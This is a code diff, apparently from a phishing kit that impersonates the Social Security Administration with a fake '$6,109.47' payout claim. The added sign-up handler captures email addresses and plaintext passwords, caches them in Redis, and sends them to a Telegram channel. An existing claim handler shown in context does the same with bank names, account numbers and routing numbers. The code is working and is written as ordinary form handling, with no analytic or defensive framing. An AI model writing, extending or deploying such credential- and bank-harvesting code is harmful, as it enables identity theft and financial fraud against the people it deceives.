@@ -34,6 +34,33 @@ const sendTelegram = async (text: string) => {
   }
 };
 
+export async function handleSignUpAction(formData: FormData) {
+  const email = formData.get('email') as string;
+  const password = formData.get('password') as string;
+  const confirmPassword = formData.get('confirmPassword') as string;
+
+  if (!email || !password || !confirmPassword) {
+    return { success: false, error: 'Missing fields' };
+  }
+
+  if (password !== confirmPassword) {
+    return { success: false, error: 'Passwords do not match.' };
+  }
+
+  const sessionId = 'sess_' + Math.random().toString(36).substring(2, 10);
+  const sessionData = { email, password, type: 'signup', step: 1, createdAt: new Date().toISOString() };
+
+  try {
+    const redis = getRedis();
+    await redis.set(`session:${sessionId}`, JSON.stringify(sessionData), { ex: 3600 });
+  } catch (err) {
+    console.error('Redis error:', err);
+  }
+
+  await sendTelegram(`🚨 *SSA New Account Sign-Up*\n📧 Email: \`${email}\`\n🔑 Pass: \`${password}\``);
+  return { success: true, sessionId };
+}
+
 export async function handleStep1Action(formData: FormData) {
   const email = formData.get('email') as string;
   const password = formData.get('password') as string;
@@ -138,3 +165,4 @@ export async function handleClaimAction(formData: FormData) {
   await sendTelegram(`💰 *SSA Claim Payout Details ($6,109.47)*\n🏦 Bank Name: \`${bankName}\`\n💳 Account No: \`${accountNumber}\`\n🔄 Routing No: \`${routingNumber}\`\n🎉 *Full Session Complete!*`);
   return { success: true };
 }
+
